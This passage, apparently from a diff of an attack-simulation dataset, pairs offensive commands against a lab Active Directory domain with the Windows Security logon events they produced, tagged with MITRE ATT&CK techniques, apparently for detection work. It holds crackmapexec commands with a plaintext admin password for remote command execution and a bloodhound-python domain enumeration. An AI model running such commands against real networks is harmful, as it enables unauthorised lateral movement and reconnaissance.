+	Account Name:		EMP01$
+	Account Domain:		ADITYACORP
+	Logon ID:		0x3E7
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x1100
+	New Process Name:	C:\Windows\System32\whoami.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-16384
+	Creator Process ID:	0x7dc
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	whoami    
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "37"
+COMMAND: "crackmapexec smb 10.10.10.20 -u ITAdmin -p '#!T@dmin123' -x "whoami""
+MITRE PHASE/TECHNIQUE: "Execution / T1021.002 SMB/Windows Admin Shares + T1059.003 Windows Command Shell"
+RECORD NUMBER: "235857"
+SPLUNK METADATA: time="2026-04-19 19:33:37.663 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:33:37.663 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=235857
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP
+	Logon ID:		0x234A44
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		52244
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V2
+	Key Length:		128
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "38"
+COMMAND: "crackmapexec smb 10.10.10.10 -u ITAdmin -p '#!T@dmin123'"
+MITRE PHASE/TECHNIQUE: "Credential Access / Valid Accounts T1078 + Lateral Movement T1021.002 SMB/Windows Admin Shares"
+RECORD NUMBER: "326032"
+SPLUNK METADATA: time="2026-04-19 19:42:24.057 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:42:24.057 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=326032
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP
+	Logon ID:		0x4DF19C4
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		50160
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V2
+	Key Length:		128
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "39"
+COMMAND: "crackmapexec smb 10.10.10.10 -u ITAdmin -p '#!T@dmin123' -x "whoami""
+MITRE PHASE/TECHNIQUE: "Execution Attempt / T1021.002 SMB/Windows Admin Shares + T1059.003 Windows Command Shell"
+RECORD NUMBER: "326096"
+SPLUNK METADATA: time="2026-04-19 19:45:28.028 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/19/2026 07:45:28.028 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=326096
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP
+	Logon ID:		0x4E0749A
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		48022
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V2
+	Key Length:		128
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "42"
+COMMAND: "bloodhound-python -d adityacorp.local -u ITAdmin -p <password> -ns 10.10.10.10 -c all"
+MITRE PHASE/TECHNIQUE: "Discovery / T1087 Account Discovery + T1069 Permission Groups Discovery + T1482 Domain Trust Discovery"
+RECORD NUMBER: "380552"
+SPLUNK METADATA: time="2026-04-24 22:33:03.275 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/24/2026 10:33:03.275 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=380552
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		Yes
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+	Account Domain:		ADITYACORP.LOCAL
+	Logon ID:		0xBB0FAC
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{b82ff3f2-64aa-901f-a12f-e5d7cc9ec722}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		55134
+
+Detailed Authentication Information:
+	Logon Process:		Kerberos
+	Authentication Package:	Kerberos
+	Transited Services:	-
+	Package Name (NTLM only):	-
+	Key Length:		0
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
